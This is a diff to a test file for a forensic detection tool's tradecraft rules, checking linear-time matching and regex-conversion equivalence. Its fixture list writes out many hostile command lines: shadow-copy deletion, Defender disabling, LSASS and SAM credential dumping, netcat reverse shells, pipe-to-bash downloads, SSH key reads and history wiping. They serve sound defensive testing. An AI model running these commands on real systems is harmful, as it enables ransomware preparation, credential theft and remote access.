@@ -1,6 +1,14 @@
 import { describe, it, expect } from "vitest";
 import { expectLinearScan } from "../helpers/growth.js";
-import { SUSP_CMD, TRADECRAFT_RULES, tradecraftSignal } from "../../src/analysis/tradecraftRules.js";
+import { onePassRegex } from "../../src/analysis/onePassRegex.js";
+import {
+  STRONG_CMD,
+  STRONG_CMD_WRITTEN,
+  SUSP_CMD,
+  SUSP_CMD_WRITTEN,
+  TRADECRAFT_RULES,
+  tradecraftSignal,
+} from "../../src/analysis/tradecraftRules.js";
 import { reconTechniques } from "../../src/analysis/reconTechniques.js";
 
 // Each case is a real (or representative) command line drawn from the DFIR Report corpus.
@@ -648,5 +656,149 @@ describe("tradecraftRules — recovery and log destruction through Start-Process
     expect(rules).toHaveLength(1);
     const run = (n: number) => rules[0].re.test(`${prog} -Arg `.repeat(n));
     expect(expectLinearScan(`${prog} rule`, run, 1000)).toBe(false);
+  });
+});
+
+// A command line comes from evidence, so an attacker chooses how often a program name is repeated on it.
+describe("tradecraftRules — a long command line is read in linear time (#4227)", () => {
+  const rulesFor = (cmd: string) => TRADECRAFT_RULES.filter((rule) => rule.re.test(cmd));
+
+  it.each([
+    ["the shadow-copy rule", "vssadmin delete shadows", "vssadmin"],
+    ["the boot-settings rule", "bcdedit /set recoveryenabled no", "bcdedit"],
+    ["the backup rule", "wbadmin delete catalog", "wbadmin"],
+  ])("%s, with the program name repeated", (label, match, word) => {
+    const rules = rulesFor(match);
+    expect(rules).toHaveLength(1);
+    for (const gap of [" ", "\r"]) {
+      const run = (n: number) => tradecraftSignal("", `${word}${gap}`.repeat(n), rules);
+      expect(expectLinearScan(label, run, 500)).toBeNull();
+    }
+  });
+
+  // Many services stopped on one line is ordinary ransomware preparation, and has three parts to find.
+  it.each([
+    ["net stop", 'net stop "SvcA1" /y & '],
+    ["sc config", "sc config SvcA1 start= disabled & "],
+  ])("the Defender service rule, on a chain of `%s`", (label, link) => {
+    const rules = rulesFor("net stop WinDefend");
+    expect(rules).toHaveLength(1);
+    const run = (n: number) => tradecraftSignal("", link.repeat(n), rules);
+    expect(expectLinearScan(label, run, 40)).toBeNull();
+  });
+});
+
+// The rules are tested in a converted form (onePassRegex.ts). It must match exactly what the pattern as
+// written matches. A new rule with an open run needs a command here that it matches.
+describe("tradecraftRules — the converted rules match what the written ones match (#4227)", () => {
+  const COMMANDS = [
+    "Set-MpPreference -DisableRealtimeMonitoring 1 -MapsReporting 0 -ExclusionPath C:\\Temp",
+    "Add-MpPreference -ExclusionProcess a.exe",
+    "Uninstall-WindowsFeature -Name Windows-Defender",
+    "net.exe stop WinDefend & sc config Sense start= disabled",
+    "TamperProtection /d 0 & RunAsPPL /d 0 & DisableRestrictedAdmin /d 0",
+    "SystemSettingsAdminFlows.exe Defender 1",
+    "reg add HKLM\\SYSTEM\\Services\\mpssvc /v Start /d 4 & reg add HKCU\\Example\\Run",
+    "UseLogonCredential /d 1 & EnableLUA /d 0 & ConsentPromptBehaviorAdmin /d 0",
+    "msiexec.exe /quiet /i https://example.com/a.msi",
+    "curl -T a.zip https://example.com/x | sudo bash",
+    "nxc smb 192.0.2.1 -M lsassy --ntds --sam",
+    "esentutl.exe /y /vss C:\\Windows\\ntds.dit & ntdsutil ac i ntds ifm",
+    "reg.exe save HKLM\\SAM a.hiv & reg save HKLM\\x \\sam",
+    "psql -c SELECT from credentials",
+    "wbadmin.exe start backup -include:C:\\ntds.dit & wbadmin delete catalog",
+    "robocopy C:\\Example \\Cookies & copy a \\Login Data",
+    "sc.exe create SvcA1 binPath= C:\\ProgramData\\a.exe & sc create SvcB2 binpath=C:\\Temp\\b.dll",
+    '"net1.exe" group "Domain Admins" user01 /add',
+    "qemu-system-x86_64.exe -nic user,hostfwd=tcp::2222-:22",
+    "vssadmin.exe delete shadows & vssadmin resize shadowstorage",
+    "wmic.exe shadowcopy delete & Win32_ShadowCopy | Remove-WmiObject",
+    "bcdedit.exe /set recoveryenabled no & bcdedit /set safeboot & bootcfg safeboot",
+    "Get-VM | Stop-VM",
+    "a.exe --encrypt x --path C:\\ & a.exe --path C:\\ --enc",
+    "net stop VeeamBackupSvc & taskkill /f /im sqlservr.exe",
+    "wmic.exe /node:192.0.2.1 process call create a.exe",
+    "psexec.exe @hosts.txt & ssh.exe -R 1:2:3 & ssh -D 1080 & plink -R 1 & portfwd -R 1",
+    "nc.exe 192.0.2.1 443 -e /bin/sh & nc 192.0.2.1 -e cmd.exe",
+    "rclone.exe copy C:\\Example mega:x & restic backup -r rest:http://192.0.2.1",
+    "rar.exe a -ep1 a.rar",
+    "Invoke-RestMethod https://example.com/_bulk -Method Post -Body x -InFile a",
+    "ftp.exe -s:a.txt & bitsadmin.exe /transfer x /upload https://example.com",
+    "anydesk.exe --silent --set-password",
+    "Add-Type -MemberDefinition x -Name AdjPriv",
+    "rm -rf a.tgz ~/.bash_history",
+    "echo x >\n.bash_history ; ln -s /dev/null ~/.zsh_history",
+    "cat /srv/app/.env /root/.ssh/id_rsa",
+    "tar czf a.tgz /tmp/x dump.sql",
+    "rundll32 comsvcs.dll, MiniDump 1 a.dmp & procdump -ma lsass",
+    "certutil.exe -f -urlcache https://example.com/a",
+  ];
+  const JOINS = [
+    " ",
+    " ",
+    " ",
+    " ",
+    "  ",
+    "",
+    "\n",
+    "\r",
+    "\r\n",
+    "\u2028",
+    "\u2029",
+    ' "',
+    "' ",
+    ";",
+    "|",
+    ">",
+  ];
+
+  // mulberry32: the same texts on every run.
+  const random = (seed: number) => () => {
+    seed = (seed + 0x6d2b79f5) | 0;
+    let t = Math.imul(seed ^ (seed >>> 15), 1 | seed);
+    t = (t + Math.imul(t ^ (t >>> 7), 61 | t)) ^ t;
+    return ((t ^ (t >>> 14)) >>> 0) / 4294967296;
+  };
+
+  // One to three commands, their words dropped, repeated, moved and joined by spaces, line ends or
+  // punctuation.
+  const mixedTexts = (count: number): string[] => {
+    const next = random(4227);
+    const pick = <T>(from: readonly T[]): T => from[Math.floor(next() * from.length)];
+    return Array.from({ length: count }, (_, i) => {
+      const extra = Array.from({ length: Math.floor(next() * 3) }, () => pick(COMMANDS));
+      const words = [COMMANDS[i % COMMANDS.length], ...extra].flatMap((cmd) => cmd.split(" "));
+      const mixed = words.flatMap((word) => {
+        const roll = next();
+        if (roll < 0.06) return [];
+        if (roll < 0.14) return [word, word];
+        return roll < 0.24 ? [pick(words), word] : [word];
+      });
+      const lineEnds = next() < 0.5;
+      return mixed
+        .map((word) => {
+          const join = next() < 0.8 ? " " : pick(JOINS);
+          return word + (lineEnds || !/[\n\r\u2028\u2029]/.test(join) ? join : " ");
+        })
+        .join("");
+    });
+  };
+
+  it("on commands with their words dropped, repeated, moved and split over lines", () => {
+    const pairs = [
+      ...TRADECRAFT_RULES.map((rule) => ({ written: rule.re, converted: onePassRegex(rule.re) })),
+      { written: STRONG_CMD_WRITTEN, converted: STRONG_CMD },
+      { written: SUSP_CMD_WRITTEN, converted: SUSP_CMD },
+    ].filter(({ written, converted }) => converted !== written);
+    expect(pairs.length).toBeGreaterThan(50);
+
+    const texts = mixedTexts(4000);
+    for (const { written, converted } of pairs) {
+      const matched = texts.filter((text) => written.test(text));
+      expect(matched.length, `add a command that ${written} matches`).toBeGreaterThan(20);
+      expect(matched.length, `${written} matches every text`).toBeLessThan(texts.length);
+      const differs = texts.find((text) => written.test(text) !== converted.test(text));
+      expect(differs, String(written)).toBeUndefined();
+    }
   });
 });
